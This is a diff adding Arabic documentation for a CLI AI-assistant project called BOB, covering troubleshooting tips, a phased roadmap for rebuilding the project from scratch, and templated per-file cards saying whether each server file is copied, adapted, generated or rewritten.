+| `client/components/ui/` | مكونات واجهة المستخدم (Buttons, Cards, Dialogs...) |
+
+---
+
+## 15. استكشاف الأخطاء وحلولها السريعة
+
+### 1. خطأ `401 Unauthorized` عند استخدام الـ CLI:
+* **السبب:** انتهت صلاحية الجلسة أو لم يتم تسجيل الدخول.
+* **الحل:** نفذ `BOB login` وسجل الدخول من جديد.
+
+### 2. خطأ `Cannot reach API server`:
+* **السبب:** السيرفر الخلفي غير قيد التشغيل أو لم يتم ضبط رابطه بشكل سليم.
+* **الحل:** تأكد من تشغيل `npm run dev` في `server/`، أو نفذ `BOB setup` واضبط رابط السيرفر المنشور (مثل `https://bob-api.onrender.com`).
+
+### 3. خطأ `AI Model 503 Overloaded`:
+* **الحل:** النظام مزود بتبديل ذاتي تلقائي (Failover). كما يمكنك تشغيل `BOB setup` واختيار نموذج آخر أو التبديل إلى نموذج Ollama المحلي المجاني.
+
+
+---
+
+## 16. خارطة إعادة البناء من الصفر (Rebuild Roadmap from Zero)
+
+هذه الخارطة تخبرك كيف تعيد بناء المشروع كاملا في مجلد جديد فارغ اسمه `BOB-NEW` بجانب الملف الأساسي، خطوة بخطوة، بدون تكرار، وبدون أن تلوث الأصل.
+
+### 16.1 القاعدة الذهبية: انسخ أم ولّد أم اكتب؟
+
+| القرار | متى تختاره | ماذا تفعل بالملف الأساسي |
+
+| :--- | :--- | :--- |
+
+| انسخ كما هو | كود أمني أو بنية حساسة مجربة | افتح الملف الأساسي وانسخ محتواه كاملا ثم الصقه في مشروعك الجديد |
+
+| انسخ ثم بدل القيم | هيكل سليم لكن القيم خاصة بك | انسخ الهيكل وغير الأسماء والروابط والمفاتيح فقط |
+
+| ولّد بالأمر ثم قارن | ملف تولده الأداة أفضل من النسخ | نفذ أمر التهيئة في مشروعك الجديد ثم انقل الخانات المهمة من الأساسي |
+
+| افهم ثم اكتب بأسلوبك | منطق ذكاء أو واجهة تريد تملكها | اقرأ الأساسي للفهم فقط ثم اكتب نسختك بنفس أسماء الدوال |
+
+
+### 16.2 ترتيب المراحل من 0 إلى 11 بدون تكرار
+
+- **المرحلة 0: تجهيز الجهاز والأدوات** — تثبيت Node و Git وفهم فكرة BYOK قبل لمس أي كود.
+- **المرحلة 1: تأسيس مجلدات المشروع** — إنشاء مجلدي server و client وملفات التجاهل في مشروع جديد فارغ.
+- **المرحلة 2: تهيئة السيرفر وحزمه** — توليد package.json جديد وتثبيت كل الاعتماديات بالأوامر.
+- **المرحلة 3: إعداد قاعدة البيانات** — إنشاء قاعدة Neon ثم نسخ المخطط ثم التوليد والدفع.
+- **المرحلة 4: بناء طبقة الإعداد والأمان** — نسخ ملفات env و db و auth والحراس الأمنيين.
+- **المرحلة 5: بناء واجهة API** — نسخ المسارات والمتحكمات والوسطاء بنفس الأسماء.
+- **المرحلة 6: بناء محرك CLI** — نسخ main وإعدادات المستخدم وعميل API ثم كتابة الأوامر.
+- **المرحلة 7: بناء محرك الذكاء الاصطناعي** — فهم المصنع والخدمة ثم كتابة الأطوار بأسلوبك.
+- **المرحلة 8: بناء واجهة الويب** — توليد Next.js بالأمر ثم نسخ الصفحات وتخصيص النصوص.
+- **المرحلة 9: التشغيل المحلي والفحص** — الفحص اللغوي والبناء والتشغيل على المنفذين ثم أوامر BOB.
+- **المرحلة 10: النشر على المنصات** — رفع GitHub ثم نشر Render و Vercel وربط الروابط الثلاثة.
+- **المرحلة 11: نشر الحزمة على npm** — تسجيل الدخول ورفع الإصدار والنشر والتجربة كمستخدم.
+
+كل مرحلة لها بطاقة تحقق في الفصل 20، وكل أمر تيرمينال مذكور مرة واحدة فقط في الفصل 19 ونشير إليه برقمه.
+
+## 17. المراحل التفصيلية خطوة بخطوة (Phases 0-11 Step by Step)
+
+في هذا الفصل كل مرحلة مقسمة إلى: الهدف، الملفات المعنية، هل تنسخ أم تكتب، الأوامر برقمها من الفصل 19، ثم علامة التحقق.
+
+### 17.0 كيف تقرأ كل مرحلة
+
+كل مرحلة تذكر أرقام الأوامر من الفصل 19 بدل تكرار نص الأمر. مثال: عبارة (نفذ الأمر 8) تعني ارجع للفصل 19 سطر الأمر رقم 8 ونفذه حرفيا.
+
+### المرحلة 0: تجهيز الجهاز والأدوات
+
+قبل أن تنشئ أي مجلد تأكد أن جهازك جاهز. نفذ الأمرين 1 و 2 و 3 من الفصل 19 وسجل إصداراتك. افهم فكرة BYOK من الفصل 1 في الأصل: السيرفر للمصادقة والتخزين فقط، ومفتاح الذكاء يبقى على جهاز المستخدم. لا تنسخ أي ملف في هذه المرحلة. التحقق: إصدار Node ظاهر ويحقق الشرط.
+
+- الملفات المعنية: لا يوجد ملف بعد.
+- قرار النسخ: لا تنسخ شيئا.
+- الأوامر: رقم 1، رقم 2، رقم 3.
+- التحقق: راجع بطاقة المرحلة 0 في الفصل 20 قبل المتابعة.
+
+### المرحلة 1: تأسيس مجلدات المشروع
+
+أنشئ مجلد BOB-NEW بجانب الملف الأساسي بالأمر 4 ثم ادخله بالأمر 5 ثم أنشئ server و client بالأمر 6. لا تنشئ أي ملف يدوي بعد. التحقق: مجلدان فارغان فقط.
+
+- الملفات المعنية: مجلدات فقط.
+- قرار النسخ: توليد بالأوامر.
+- الأوامر: رقم 4، رقم 5، رقم 6.
+- التحقق: راجع بطاقة المرحلة 1 في الفصل 20 قبل المتابعة.
+
+### المرحلة 2: تهيئة السيرفر وحزمه
+
+ادخل server بالأمر 7 وولد package.json بالأمر 8 ثم ثبت الحزم بالأوامر 9 إلى 14 ثم ولد tsconfig بالأمر 15. بعد التثبيت انسخ فقط الحقول المهمة من server/package.json الأساسي: الاسم والنسخة والـ bin والـ scripts والـ engines. لا تنسخ الاعتماديات لصقا لأن التثبيت ثبتها فعلا. التحقق: مجلد node_modules موجود.
+
+- الملفات المعنية: server/package.json.
+- قرار النسخ: ولد بالأمر ثم قارن.
+- الأوامر: رقم 7، رقم 8، رقم 9، رقم 10، رقم 11، رقم 12، رقم 13، رقم 14، رقم 15.
+- التحقق: راجع بطاقة المرحلة 2 في الفصل 20 قبل المتابعة.
+
+### المرحلة 3: إعداد قاعدة البيانات
+
+ولد هيكل Prisma بالأمر 16 ثم افتح الملف الأساسي server/prisma/schema.prisma وانسخ محتواه كاملا والصقه في مشروعك الجديد لأن أي نقص يكسر العلاقات. ثم نفذ الأمر 17 للتوليد والأمر 18 للدفع بعد ضبط DATABASE_URL. التحقق: لا أخطاء في الدفع.
+
+- الملفات المعنية: server/prisma/schema.prisma.
+- قرار النسخ: انسخ المخطط كاملا.
+- الأوامر: رقم 16، رقم 17، رقم 18.
+- التحقق: راجع بطاقة المرحلة 3 في الفصل 20 قبل المتابعة.
+
+### المرحلة 4: بناء طبقة الإعداد والأمان
+
+انسخ من الأساسي: lib/env.ts و lib/db.ts و lib/auth.ts و lib/logger.ts وكل الحراس lib/ssrf-guard.ts و lib/shell-command-guard.ts و lib/safe-path.ts وكل ملفات التحقق والحد. بدل القيم الخاصة بك فقط. التحقق: typecheck يمر.
+
+- الملفات المعنية: server/src/lib/*.
+- قرار النسخ: انسخ كما هو.
+- الأوامر: رقم 19.
+- التحقق: راجع بطاقة المرحلة 4 في الفصل 20 قبل المتابعة.
+
+### المرحلة 5: بناء واجهة API
+
+انسخ المسارات والمتحكمات والوسطاء بنفس أسماء الملفات والدوال المصدرة تماما لأنها مستوردة بالاسم. ابدأ بـ routes/index ثم الباقي. التحقق: لا أخطاء استيراد.
+
+- الملفات المعنية: server/src/http/**/*.
+- قرار النسخ: انسخ الهيكل وافهمه.
+- الأوامر: رقم 19.
+- التحقق: راجع بطاقة المرحلة 5 في الفصل 20 قبل المتابعة.
+
+### المرحلة 6: بناء محرك CLI
+
+انسخ main.ts و user-config.ts و api-client.ts و date-formatter.ts كما هي. ثم اقرأ أوامر setup و doctor و login و wakeUp و history من الأساسي واكتبها بأسلوبك مع الحفاظ على أسماء الدوال. التحقق: الأوامر تظهر في المساعدة.
+
+- الملفات المعنية: server/src/cli/**/*.
+- قرار النسخ: مختلط حسب البطاقة.
+- الأوامر: رقم 20، رقم 21، رقم 22، رقم 23، رقم 24، رقم 25.
+- التحقق: راجع بطاقة المرحلة 6 في الفصل 20 قبل المتابعة.
+
+### المرحلة 7: بناء محرك الذكاء الاصطناعي
+
+اقرأ model.factory.ts و ai-service.ts من الأساسي للفهم فقط ثم اكتب نسختك بنفس أسماء الدوال والواجهات. لا تغير أسماء الدوال المصدرة. التحقق: البناء ينجح.
+
+- الملفات المعنية: server/src/cli/ai/*.
+- قرار النسخ: افهم ثم اكتب.
+- الأوامر: رقم 20.
+- التحقق: راجع بطاقة المرحلة 7 في الفصل 20 قبل المتابعة.
+
+### المرحلة 8: بناء واجهة الويب
+
+ولد هيكل Next.js بالأمر 27 ولا تنسخ مجلد client أبدا. ثم ثبت better-auth بالأمر 28 وهيئ shadcn بالأمر 29. بعدها انسخ الصفحات والمكونات من الأساسي وخصص النصوص فقط. التحقق: lint و build ينجحان.
+
+- الملفات المعنية: client/**/*.
+- قرار النسخ: ولد ثم انسخ وخصص.
+- الأوامر: رقم 26، رقم 27، رقم 28، رقم 29، رقم 30، رقم 31، رقم 32.
+- التحقق: راجع بطاقة المرحلة 8 في الفصل 20 قبل المتابعة.
+
+### المرحلة 9: التشغيل المحلي والفحص
+
+نفذ الفحص والبناء والتشغيل بالترتيب: typecheck ثم build ثم dev للسيرفر ثم lint و build و dev للواجهة ثم أوامر BOB الأربعة من نسختك الجديدة. أي فشل توقف عنده وأصلحه قبل المتابعة. التحقق: doctor يقول كل شيء سليم.
+
+- الملفات المعنية: التشغيل فقط.
+- قرار النسخ: لا نسخ جديد.
+- الأوامر: رقم 19، رقم 20، رقم 21، رقم 22، رقم 23، رقم 24، رقم 25، رقم 30، رقم 31، رقم 32.
+- التحقق: راجع بطاقة المرحلة 9 في الفصل 20 قبل المتابعة.
+
+### المرحلة 10: النشر على المنصات
+
+ارفع مشروعك الجديد إلى GitHub بالأوامر 33 إلى 38 ثم انشر السيرفر على Render ثم الواجهة على Vercel ثم اربط الروابط الثلاثة كما في الفصل 8 الأصلي. التحقق: الرابطان العامان يعملان.
+
+- الملفات المعنية: ربط فقط.
+- قرار النسخ: لا نسخ.
+- الأوامر: رقم 33، رقم 34، رقم 35، رقم 36، رقم 37، رقم 38.
+- التحقق: راجع بطاقة المرحلة 10 في الفصل 20 قبل المتابعة.
+
+### المرحلة 11: نشر الحزمة على npm
+
+من داخل server نفذ login ثم version ثم publish بالأوامر 39 إلى 41 ثم جرب التثبيت العالمي بالأمر 42 من أي مكان. التحقق: التثبيت العالمي يعمل.
+
+- الملفات المعنية: النشر فقط.
+- قرار النسخ: لا نسخ.
+- الأوامر: رقم 39، رقم 40، رقم 41، رقم 42.
+- التحقق: راجع بطاقة المرحلة 11 في الفصل 20 قبل المتابعة.
+
+## 18. بطاقات الملفات: انسخ أم عدّل أم اكتب (Copy Adapt Write)
+
+القاعدة: كل ملف له بطاقة واحدة فقط. البطاقة تخبرك بقرار واحد من أربعة، وماذا تأخذ من الملف الأساسي بالضبط، وماذا تكتب بنفسك. اقرأ بطاقة الملف قبل لمسه.
+
+### 18.0 مفتاح القرارات الأربعة
+
+- **انسخ كما هو:** افتح الملف الأساسي وانسخ كل محتواه والصقه. لا تغير حرفا إلا بعد أن يعمل المشروع.
+- **انسخ ثم بدل القيم:** انسخ الهيكل وغير القيم الخاصة بك فقط.
+- **ولّد بالأمر ثم قارن:** نفذ أمر التهيئة ثم انقل الخانات المهمة من الأساسي.
+- **افهم ثم اكتب بأسلوبك:** اقرأ للفهم فقط ثم اكتب نسختك بنفس أسماء الدوال المصدرة.
+
+### بطاقة 1: server/package.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 2.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 2: server/tsconfig.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 2.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 3: server/tsconfig.build.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 2.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 4: server/tsconfig.scripts.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 2.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 5: server/prisma.config.ts
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 3.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 6: server/prisma/schema.prisma
+
+- القرار: **انسخ المخطط كاملا**.
+- لماذا: مخطط قاعدة البيانات يؤخذ كاملا من الملف الأساسي. أي نقص في موديل يكسر الهجرات والعلاقات.
+- من أي مرحلة: المرحلة 3.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/prisma/schema.prisma` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 7: server/.env.example
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 8: server/render.yaml
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 2.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 9: server/.npmignore
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 10: server/.gitignore
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 11: server/scripts/postinstall.mjs
+
+- القرار: **انسخ كما هو**.
+- لماذا: سكربتات التثبيت والبناء عامة ولا تحتوي شيئا خاصا بمشروعك. انسخها دون تغيير.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/scripts/postinstall.mjs` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 12: server/scripts/prepare.mjs
+
+- القرار: **انسخ كما هو**.
+- لماذا: سكربتات التثبيت والبناء عامة ولا تحتوي شيئا خاصا بمشروعك. انسخها دون تغيير.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/scripts/prepare.mjs` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 13: server/src/index.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/index.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 14: server/src/app.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/app.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 15: server/src/lib/env.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/env.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 16: server/src/lib/db.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/db.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 17: server/src/lib/auth.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/auth.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 18: server/src/lib/logger.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/logger.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 19: server/src/lib/api-error.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/api-error.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 20: server/src/lib/validators.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/validators.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 21: server/src/lib/validation-helpers.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/validation-helpers.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 22: server/src/lib/rate-limit.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/rate-limit.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 23: server/src/lib/ssrf-guard.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/ssrf-guard.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 24: server/src/lib/shell-command-guard.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/shell-command-guard.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 25: server/src/lib/safe-path.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/safe-path.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 26: server/src/lib/text-sanitizer.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/text-sanitizer.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 27: server/src/lib/message-content.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/lib/message-content.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 28: server/src/http/auth-context.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/auth-context.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 29: server/src/http/middleware/require-auth.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/middleware/require-auth.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 30: server/src/http/middleware/origin-guard.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/middleware/origin-guard.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 31: server/src/http/middleware/security-headers.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/middleware/security-headers.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 32: server/src/http/middleware/rate-limit-guard.ts
+
+- القرار: **انسخ كما هو**.
+- لماذا: كود أمني وتحقق مجرب. أي إعادة كتابة من عندك قد تفتح ثغرة حقيقية. انسخه ثم اقرأه سطرا سطرا لتفهمه.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/middleware/rate-limit-guard.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 33: server/src/http/routes/index.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/routes/index.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 34: server/src/http/routes/auth.routes.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/routes/auth.routes.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 35: server/src/http/routes/conversations.routes.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
